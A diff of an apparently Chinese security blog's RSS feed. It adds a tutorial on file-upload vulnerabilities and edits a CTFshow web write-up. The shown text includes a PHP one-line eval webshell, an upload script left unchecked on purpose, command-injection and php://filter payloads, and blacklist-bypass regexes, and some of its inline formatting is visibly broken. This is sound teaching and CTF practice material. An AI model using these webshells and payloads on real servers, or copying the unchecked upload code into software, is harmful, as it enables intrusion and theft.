@@ -1,4 +1,88 @@
-<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>Web on mawei</title><link>https://mawei.org.cn/categories/web/</link><description>Recent content in Web on mawei</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><copyright>mawei-blog</copyright><lastBuildDate>Thu, 19 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://mawei.org.cn/categories/web/index.xml" rel="self" type="application/rss+xml"/><item><title>CTFshow-web入门</title><link>https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/</link><pubDate>Thu, 19 Nov 2026 00:00:00 +0000</pubDate><guid>https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/</guid><description>&lt;h2 id="信息搜集"&gt;信息搜集
+<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>Web on mawei</title><link>https://mawei.org.cn/categories/web/</link><description>Recent content in Web on mawei</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><copyright>mawei-blog</copyright><lastBuildDate>Tue, 08 Dec 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://mawei.org.cn/categories/web/index.xml" rel="self" type="application/rss+xml"/><item><title>文件上传漏洞基本漏洞原理</title><link>https://mawei.org.cn/p/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%9F%BA%E6%9C%AC%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86/</link><pubDate>Tue, 08 Dec 2026 00:00:00 +0000</pubDate><guid>https://mawei.org.cn/p/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%9F%BA%E6%9C%AC%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86/</guid><description>&lt;h2 id="文件上传漏洞file-upload-vulnerability"&gt;文件上传漏洞（File Upload Vulnerability）
+&lt;/h2&gt;&lt;p&gt;&lt;strong&gt;文件上传漏洞，就是网站在接收用户上传文件时，没有做好安全检查，导致攻击者可以上传不符合网站预期的文件，甚至可能上传具有恶意功能的文件，从而影响服务器安全。&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;例如：&lt;/p&gt;
+&lt;p&gt;一个网站有头像上传功能，正常情况下只允许用户上传 JPG、PNG 图片。&lt;/p&gt;
+&lt;p&gt;但是，由于网站的文件上传安全机制存在缺陷，攻击者可能上传其他类型的文件。如果服务器错误地将上传文件当作程序执行，就可能造成严重的安全问题。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;
+&lt;p&gt;用户上传一个可执行的脚本文件，获得了执行服务器端命令的能力&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;getshell最为常用、直接的方式&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;“文件上传”本身是一个正常的业务需求，问题在于如何安全的上传&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3 id="触发条件"&gt;触发条件
+&lt;/h3&gt;&lt;ul&gt;
+&lt;li&gt;用户能够从web网页访问到被上传的文件（直接或间接）&lt;/li&gt;
+&lt;li&gt;上传的文件被web容器解析执行&lt;/li&gt;
+&lt;li&gt;用户上传的文件通常不能被网站程序压缩、修改内容&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3 id="直接上传一句话一句话木马"&gt;直接上传一句话（一句话木马）
+&lt;/h3&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-php" data-lang="php"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;&amp;lt;?&lt;/span&gt;&lt;span class="nx"&gt;php&lt;/span&gt; &lt;span class="o"&gt;@&lt;/span&gt;&lt;span class="k"&gt;eval&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nv"&gt;$_REQUEST&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;C&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;]);&lt;/span&gt;&lt;span class="cp"&gt;?&amp;gt;&lt;/span&gt;&lt;span class="err"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;很多上传点依赖于对访问上传页面的访问权限控制&lt;/p&gt;
+&lt;p&gt;一旦上传页面暴露，直接就可以getshell&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt; 1
+&lt;/span&gt;&lt;span class="lnt"&gt; 2
+&lt;/span&gt;&lt;span class="lnt"&gt; 3
+&lt;/span&gt;&lt;span class="lnt"&gt; 4
+&lt;/span&gt;&lt;span class="lnt"&gt; 5
+&lt;/span&gt;&lt;span class="lnt"&gt; 6
+&lt;/span&gt;&lt;span class="lnt"&gt; 7
+&lt;/span&gt;&lt;span class="lnt"&gt; 8
+&lt;/span&gt;&lt;span class="lnt"&gt; 9
+&lt;/span&gt;&lt;span class="lnt"&gt;10
+&lt;/span&gt;&lt;span class="lnt"&gt;11
+&lt;/span&gt;&lt;span class="lnt"&gt;12
+&lt;/span&gt;&lt;span class="lnt"&gt;13
+&lt;/span&gt;&lt;span class="lnt"&gt;14
+&lt;/span&gt;&lt;span class="lnt"&gt;15
+&lt;/span&gt;&lt;span class="lnt"&gt;16
+&lt;/span&gt;&lt;span class="lnt"&gt;17
+&lt;/span&gt;&lt;span class="lnt"&gt;18
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-php" data-lang="php"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;&amp;lt;?&lt;/span&gt;&lt;span class="nx"&gt;php&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;if&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nx"&gt;is_uploaded_file&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nv"&gt;$_FILES&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;myfile&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;][&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;tmp_name&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;]))&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="nv"&gt;$uploaded_file&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="nv"&gt;$_FILES&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;myfile&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;][&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;tmp_name&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;];&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="nv"&gt;$file_true_name&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="nv"&gt;$_FILES&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;myfile&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;][&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;name&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;];&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="k"&gt;if&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nx"&gt;move_uploaded_file&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nv"&gt;$uploaded_file&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="nv"&gt;$file_true_name&lt;/span&gt;&lt;span class="p"&gt;))&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="k"&gt;echo&lt;/span&gt; &lt;span class="nv"&gt;$_FILES&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;myfile&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;][&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;name&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;]&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;上传成功&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="k"&gt;else&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="k"&gt;echo&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;上传失败&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;else&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="k"&gt;echo&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;上传失败&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;h3 id="防御文件上传"&gt;防御文件上传
+&lt;/h3&gt;&lt;ul&gt;
+&lt;li&gt;客户端 javascript 校验 (通常校验扩展名)&lt;/li&gt;
+&lt;li&gt;检查文件扩展名&lt;/li&gt;
+&lt;li&gt;检查 MIME 类型&lt;/li&gt;
+&lt;li&gt;随机文件名&lt;/li&gt;
+&lt;li&gt;隐藏路径&lt;/li&gt;
+&lt;li&gt;重写内容 (影响效率) imagecreatefromjpeg&amp;hellip;&lt;/li&gt;
+&lt;li&gt;检查内容是否合法&lt;/li&gt;
+&lt;/ul&gt;</description></item><item><title>CTFshow-web入门</title><link>https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/</link><pubDate>Thu, 26 Nov 2026 00:00:00 +0000</pubDate><guid>https://mawei.org.cn/p/ctfshow-web%E5%85%A5%E9%97%A8/</guid><description>&lt;h2 id="信息搜集"&gt;信息搜集
 &lt;/h2&gt;&lt;h3 id="web1"&gt;web1
 &lt;/h3&gt;&lt;p&gt;右键打开网页源代码&lt;/p&gt;
 &lt;h3 id="web2"&gt;web2
@@ -311,7 +395,7 @@
 &lt;p&gt;2.&lt;code&gt;?c=system(&amp;quot;cp fl*g.php a.txt &amp;quot;);&lt;/code&gt;&lt;/p&gt;
 &lt;p&gt;再访问/a.txt&lt;/p&gt;
 &lt;h3 id="web30"&gt;web30
-&lt;/h3&gt;&lt;p&gt;代码的核心逻辑是：通过 &lt;code&gt;GET&lt;/code&gt; 方式接收参数 &lt;code&gt;c&lt;/code&gt;，在过滤了关键词 &lt;code&gt;flag&lt;/code&gt;、&lt;code&gt;system&lt;/code&gt; 和 &lt;code&gt;php&lt;/code&gt;（不区分大小写）后，将内容传递给 &lt;code&gt;eval()&lt;/code&gt; 执行。&lt;/p&gt;
+&lt;/h3&gt;&lt;p&gt;过滤了关键词 &lt;code&gt;flag&lt;/code&gt;、&lt;code&gt;system&lt;/code&gt; 和 &lt;code&gt;php&lt;/code&gt;（不区分大小写）。&lt;/p&gt;
 &lt;h4 id="第一步查看目录文件"&gt;第一步：查看目录文件
 &lt;/h4&gt;&lt;p&gt;首先确定 flag 文件的确切名称。&lt;/p&gt;
 &lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
@@ -334,9 +418,7 @@
 &lt;/div&gt;
 &lt;/div&gt;&lt;p&gt;查看源代码&lt;/p&gt;
 &lt;h3 id="web31"&gt;web31
-&lt;/h3&gt;&lt;p&gt;代码的核心逻辑是：通过 &lt;code&gt;GET&lt;/code&gt; 方式接收参数 &lt;code&gt;c&lt;/code&gt;，在经过一个正则表达式过滤后，使用 &lt;code&gt;eval()&lt;/code&gt; 执行该字符串。&lt;/p&gt;
-&lt;h4 id="核心限制分析"&gt;核心限制分析
-&lt;/h4&gt;&lt;p&gt;正则表达式 &lt;code&gt;/flag|system|php|cat|sort|shell|\.| |\’/i&lt;/code&gt; 禁用了以下内容：&lt;/p&gt;
+&lt;/h3&gt;&lt;p&gt;正则表达式 &lt;code&gt;/flag|system|php|cat|sort|shell|\.| |\’/i&lt;/code&gt; 禁用了以下内容：&lt;/p&gt;
 &lt;ul&gt;
 &lt;li&gt;&lt;strong&gt;关键词&lt;/strong&gt;：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;sort&lt;/code&gt;, &lt;code&gt;shell&lt;/code&gt;（且不区分大小写）。&lt;/li&gt;
 &lt;li&gt;&lt;strong&gt;特殊符号&lt;/strong&gt;：&lt;code&gt;.&lt;/code&gt; (点), &lt;code&gt; &lt;/code&gt; (空格), &lt;code&gt;'&lt;/code&gt; (单引号)。&lt;/li&gt;
@@ -348,7 +430,7 @@
 &lt;li&gt;&lt;code&gt;passthru()&lt;/code&gt;&lt;/li&gt;
 &lt;li&gt;&lt;code&gt;exec()&lt;/code&gt;&lt;/li&gt;
 &lt;li&gt;&lt;code&gt;shell_exec()&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;反引号 (```)&lt;/strong&gt;：这是 &lt;code&gt;shell_exec()&lt;/code&gt; 的快捷方式，非常适合绕过关键字过滤。&lt;/li&gt;
+&lt;li&gt;**反引号 (`` &lt;code&gt;)**：这是 &lt;/code&gt;shell_exec()` 的快捷方式，非常适合绕过关键字过滤。&lt;/li&gt;
 &lt;/ul&gt;
 &lt;h5 id="2-绕过空格限制"&gt;2. 绕过空格限制
 &lt;/h5&gt;&lt;p&gt;在 Linux 环境下，可以使用以下字符代替空格：&lt;/p&gt;
@@ -379,19 +461,7 @@
 &lt;li&gt;&lt;code&gt;f*&lt;/code&gt; 绕过 &lt;code&gt;flag&lt;/code&gt;。&lt;/li&gt;
 &lt;/ul&gt;
 &lt;h3 id="web32"&gt;web32
-&lt;/h3&gt;&lt;h4 id="1-代码逻辑分析"&gt;1. 代码逻辑分析
-&lt;/h4&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;error_reporting(0);&lt;/code&gt;&lt;/strong&gt;：关闭错误报告，增加调试难度。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;isset($_GET['c'])&lt;/code&gt;&lt;/strong&gt;：检查是否通过 GET 请求传入了参数 &lt;code&gt;c&lt;/code&gt;。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;preg_match(...)&lt;/code&gt;&lt;/strong&gt;：这是一个&lt;strong&gt;黑名单&lt;/strong&gt;过滤。如果你的输入包含以下任何字符或单词，程序就会停止：
-&lt;ul&gt;
-&lt;li&gt;关键字：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;sort&lt;/code&gt;, &lt;code&gt;shell&lt;/code&gt;, &lt;code&gt;echo&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;特殊符号：&lt;code&gt;.&lt;/code&gt; (点), &lt;code&gt; &lt;/code&gt; (空格), &lt;code&gt;'&lt;/code&gt; (单引号), ``` (反引号), &lt;code&gt;;&lt;/code&gt; (分号), &lt;code&gt;(&lt;/code&gt; (左括号)&lt;/li&gt;
-&lt;/ul&gt;
-&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;eval($c);&lt;/code&gt;&lt;/strong&gt;：如果绕过了过滤，参数 &lt;code&gt;c&lt;/code&gt; 的内容将作为 PHP 代码执行。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h4 id="2-绕过思路"&gt;2. 绕过思路
+&lt;/h3&gt;&lt;h4 id="绕过思路-1"&gt;绕过思路
 &lt;/h4&gt;&lt;p&gt;由于 &lt;code&gt;(&lt;/code&gt; 和 &lt;code&gt;;&lt;/code&gt; 被过滤，我们无法直接调用函数（如 &lt;code&gt;system()&lt;/code&gt;），也无法写出标准的多行语句。我们需要利用 PHP 的&lt;strong&gt;语言构造器&lt;/strong&gt;和&lt;strong&gt;短标签&lt;/strong&gt;特性。&lt;/p&gt;
 &lt;h5 id="a-绕过分号-"&gt;A. 绕过分号 &lt;code&gt;;&lt;/code&gt;
 &lt;/h5&gt;&lt;p&gt;在 PHP 的 &lt;code&gt;eval()&lt;/code&gt; 中，你可以使用 &lt;code&gt;?&amp;gt;&lt;/code&gt;（PHP 结束标签）来代替分号。&lt;/p&gt;
@@ -401,7 +471,7 @@
 &lt;/h5&gt;&lt;p&gt;在 Linux 环境下，URL 中可以使用 &lt;code&gt;%09&lt;/code&gt; (Tab 键) 或 &lt;code&gt;$IFS$9&lt;/code&gt; 等方式绕过。但在 PHP 代码中，如果 &lt;code&gt;include&lt;/code&gt; 后紧跟变量，有时连空格都不需要。&lt;/p&gt;
 &lt;h5 id="d-绕过-flag-等关键字"&gt;D. 绕过 &lt;code&gt;flag&lt;/code&gt; 等关键字
 &lt;/h5&gt;&lt;p&gt;最常用的技巧是&lt;strong&gt;参数逃逸&lt;/strong&gt;：在 &lt;code&gt;c&lt;/code&gt; 中执行一个不被过滤的语句，去调用另一个不受过滤限制的参数（如 &lt;code&gt;$_GET[1]&lt;/code&gt;）。&lt;/p&gt;
-&lt;h4 id="3-常见的攻击-payload"&gt;3. 常见的攻击 Payload
+&lt;h4 id="payload"&gt;Payload
 &lt;/h4&gt;&lt;h5 id="利用-include-和伪协议读取文件"&gt;利用 &lt;code&gt;include&lt;/code&gt; 和伪协议读取文件
 &lt;/h5&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
 &lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
@@ -417,16 +487,7 @@
 &lt;/ul&gt;
 &lt;h3 id="web33"&gt;web33
 &lt;/h3&gt;&lt;h4 id="1-核心过滤分析"&gt;1. 核心过滤分析
-&lt;/h4&gt;&lt;p&gt;正则表达式&lt;/p&gt;
-&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
-&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
-&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
-&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
-&lt;td class="lntd"&gt;
-&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;/flag|system|php|cat|sort|shell|\.| |\&amp;#39;|\`|echo|\;|\(|\&amp;#34;/i
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
-&lt;/div&gt;
-&lt;/div&gt;&lt;p&gt;过滤了以下内容：&lt;/p&gt;
+&lt;/h4&gt;&lt;p&gt;过滤了以下内容：&lt;/p&gt;
 &lt;ul&gt;
 &lt;li&gt;&lt;strong&gt;关键词&lt;/strong&gt;：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;sort&lt;/code&gt;, &lt;code&gt;shell&lt;/code&gt;, &lt;code&gt;echo&lt;/code&gt;（堵死了直接读取和常用的系统调用）。&lt;/li&gt;
 &lt;li&gt;&lt;strong&gt;符号&lt;/strong&gt;：
@@ -452,36 +513,6 @@
 &lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;?c=include$_GET[1]?&amp;gt;&amp;amp;1=php://filter/read=convert.base64-encode/resource=flag.php
 &lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
 &lt;/div&gt;
-&lt;/div&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;include$_GET[1]&lt;/code&gt;&lt;/strong&gt;：&lt;code&gt;include&lt;/code&gt; 后面直接跟变量，绕过了括号限制；使用 &lt;code&gt;$_GET&lt;/code&gt; 数组绕过了引号限制（PHP 数组键名不加引号在某些配置下会当作字符串处理，或者利用 PHP 特性直接拼接）。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;?&amp;gt;&lt;/code&gt;&lt;/strong&gt;：成功绕过分号 &lt;code&gt;;&lt;/code&gt; 限制，告诉 PHP 解析器当前代码段结束。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;1&lt;/code&gt; 参数&lt;/strong&gt;：因为正则只检测变量 &lt;code&gt;c&lt;/code&gt;，所以我们在参数 &lt;code&gt;1&lt;/code&gt; 中可以自由书写被禁用的关键词，如 &lt;code&gt;php&lt;/code&gt;、&lt;code&gt;flag&lt;/code&gt;、&lt;code&gt;.&lt;/code&gt; 等。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;php://filter&lt;/code&gt;&lt;/strong&gt;：使用伪协议读取文件并将内容进行 Base64 编码。这是因为 &lt;code&gt;flag.php&lt;/code&gt; 通常包含 PHP 代码，直接 include 会被解析而不显示内容，编码后可以拿到源码。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h3 id="web34"&gt;web34
-&lt;/h3&gt;&lt;p&gt;以下内容被禁止了：&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;关键词&lt;/strong&gt;：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;sort&lt;/code&gt;, &lt;code&gt;shell&lt;/code&gt;, &lt;code&gt;echo&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;特殊字符&lt;/strong&gt;：&lt;code&gt;.&lt;/code&gt; (点), &lt;code&gt; &lt;/code&gt; (空格), &lt;code&gt;'&lt;/code&gt; (单引号), `` &lt;code&gt;(反引号),&lt;/code&gt;;&lt;code&gt;(分号),&lt;/code&gt;(&lt;code&gt;(左括号),&lt;/code&gt;:&lt;code&gt;(冒号),&lt;/code&gt;&amp;quot;` (双引号)&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h4 id="解题思路反解绕过与通配符"&gt;解题思路：反解绕过与通配符
-&lt;/h4&gt;&lt;p&gt;由于括号 &lt;code&gt;(&lt;/code&gt; 被禁用，我们无法直接调用 &lt;code&gt;system()&lt;/code&gt; 或 &lt;code&gt;eval()&lt;/code&gt; 等函数。然而，PHP 的 &lt;strong&gt;&lt;code&gt;include&lt;/code&gt;&lt;/strong&gt; 是一个&lt;strong&gt;语句&lt;/strong&gt;（Language Construct），它在不需要括号的情况下也可以工作。&lt;/p&gt;
-&lt;p&gt;我们可以通过以下链条实现绕过：&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;利用 &lt;code&gt;include&lt;/code&gt; 包含伪协议&lt;/strong&gt;：由于无法直接写字符串，我们可以利用 PHP 的动态特性。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;利用 &lt;code&gt;$_GET&lt;/code&gt; 传参绕过&lt;/strong&gt;：虽然变量 &lt;code&gt;$c&lt;/code&gt; 受到正则限制，但我们可以利用 PHP 不限制其他参数的特点，通过 &lt;code&gt;$_GET&lt;/code&gt; 传入我们要执行的恶意代码。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;配合通配符或反撇号&lt;/strong&gt;：由于本题过滤了反撇号，我们需要寻找替代方案。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h4 id="payload"&gt;Payload
-&lt;/h4&gt;&lt;p&gt;可以尝试使用 &lt;strong&gt;PHP 伪协议配合数据流&lt;/strong&gt; 或者 &lt;strong&gt;包含 &lt;code&gt;/proc/self/fd&lt;/code&gt;&lt;/strong&gt; 等技巧。但最简单且最经典的方法是利用 &lt;code&gt;include&lt;/code&gt; 结合 &lt;code&gt;$_GET&lt;/code&gt;：&lt;/p&gt;
-&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
-&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
-&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
-&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
-&lt;td class="lntd"&gt;
-&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;?c=include$_GET[1]?&amp;gt;&amp;amp;1=php://filter/read=convert.base64-encode/resource=flag.php
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
-&lt;/div&gt;
 &lt;/div&gt;&lt;p&gt;&lt;strong&gt;代码解析：&lt;/strong&gt;&lt;/p&gt;
 &lt;ul&gt;
 &lt;li&gt;&lt;strong&gt;&lt;code&gt;include$_GET[1]?&amp;gt;&lt;/code&gt;&lt;/strong&gt;：
@@ -498,6 +529,14 @@
 &lt;/ul&gt;
 &lt;/li&gt;
 &lt;/ul&gt;
+&lt;h3 id="web34"&gt;web34
+&lt;/h3&gt;&lt;p&gt;以下内容被禁止了：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;关键词&lt;/strong&gt;：&lt;code&gt;flag&lt;/code&gt;, &lt;code&gt;system&lt;/code&gt;, &lt;code&gt;php&lt;/code&gt;, &lt;code&gt;cat&lt;/code&gt;, &lt;code&gt;sort&lt;/code&gt;, &lt;code&gt;shell&lt;/code&gt;, &lt;code&gt;echo&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;特殊字符&lt;/strong&gt;：&lt;code&gt;.&lt;/code&gt; (点), &lt;code&gt; &lt;/code&gt; (空格), &lt;code&gt;'&lt;/code&gt; (单引号), `` &lt;code&gt;(反引号),&lt;/code&gt;;&lt;code&gt;(分号),&lt;/code&gt;(&lt;code&gt;(左括号),&lt;/code&gt;:&lt;code&gt;(冒号),&lt;/code&gt;&amp;quot;` (双引号)&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h4 id="payload-1"&gt;Payload
+&lt;/h4&gt;&lt;p&gt;同33&lt;/p&gt;
 &lt;h3 id="web35"&gt;Web35
 &lt;/h3&gt;&lt;h4 id="代码逻辑分析"&gt;代码逻辑分析
 &lt;/h4&gt;&lt;p&gt;代码通过 &lt;code&gt;$_GET['c']&lt;/code&gt; 接收参数，并使用 &lt;code&gt;preg_match&lt;/code&gt; 进行了严格的黑名单过滤。被过滤的关键字和字符包括：&lt;/p&gt;
@@ -505,60 +544,10 @@
